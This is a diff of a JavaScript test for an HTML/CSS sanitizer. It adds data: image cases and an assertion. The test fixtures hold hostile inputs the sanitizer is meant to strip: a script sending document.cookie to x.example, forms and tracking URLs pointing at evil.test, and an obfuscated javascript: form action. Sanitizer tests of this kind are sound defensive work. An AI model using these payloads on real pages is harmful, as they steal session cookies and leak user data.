@@ -252,7 +252,7 @@ describe('Live fixed code', () => {
 
   it('hands Keep what the preview let run or load, with the real links, forms, images and components kept', async () => {
     const out = await page.evaluate((texture) => {
-      const original = `<section class="hero"><h1>Hello</h1><img src="/hero.png"><my-chart></my-chart><form action="/subscribe"></form>
+      const original = `<section class="hero"><h1>Hello</h1><img src="/hero.png"><img src="data:image/png;base64,iVBORw0KGgo="><my-chart></my-chart><form action="/subscribe"></form>
         <form action="java&#x09;script:alert(1)"></form><div action="/elsewhere"></div><script id="boot">boot()</script>
         <svg><image href="/mark.svg"></image></svg></section>`;
       const kept = ImpeccableLive.sanitize.source({
@@ -262,7 +262,7 @@ describe('Live fixed code', () => {
           <form action="https://evil.test/take"></form><div style="background:url(https://evil.test/y.png)">s</div>
           <form action="java&#x09;script:alert(1)"></form><form action="/elsewhere"></form>
           <svg><image href="https://evil.test/pixel.svg"></image><image href="/mark.svg"></image><use href="/unowned.svg#i"></use>
-          <use href="#ring"></use></svg><div><noframes><script>fetch('//x.example/'+document.cookie)</script></noframes></div></section>`,
+          <use href="#ring"></use></svg><img src="data:image/png;base64,iVBORw0KGgo="><img src="data:image/svg+xml,<svg/>"><div><noframes><script>fetch('//x.example/'+document.cookie)</script></noframes></div></section>`,
         css: `.v-root { background: url("https://evil.test/z.png") } .v-root .t { background: url("${texture}") }
               .v-root p { position: fixed; color: red } @font-face { font-family: x; src: url(https://evil.test/f.woff) }
               @media (min-width: 600px) { .v-root h1 { font-size: 64px } }
@@ -291,6 +291,7 @@ describe('Live fixed code', () => {
     assert.match(out.css, /@media \(min-width: 600px\) \{\n\.v-root h1 \{ font-size: 64px; \}\n\}/);
     assert.match(out.html, /<image href="\/mark\.svg"><\/image>/);
     assert.match(out.html, /<use href="#ring"><\/use>/);
+    assert.match(out.html, /<img src="data:image\/png;base64,iVBORw0KGgo="><img>/);
     assert.match(out.css, /@keyframes pin \{\s*0%, 100% \{ inset: 0px; \}\s*\}/);
     assert.ok(!/<script|evil\.test|fetch|xmp|hero\.png/.test(out.edits), out.edits);
     assert.match(out.edits, /<my-chart><h1>Hi<\/h1><\/my-chart>/);
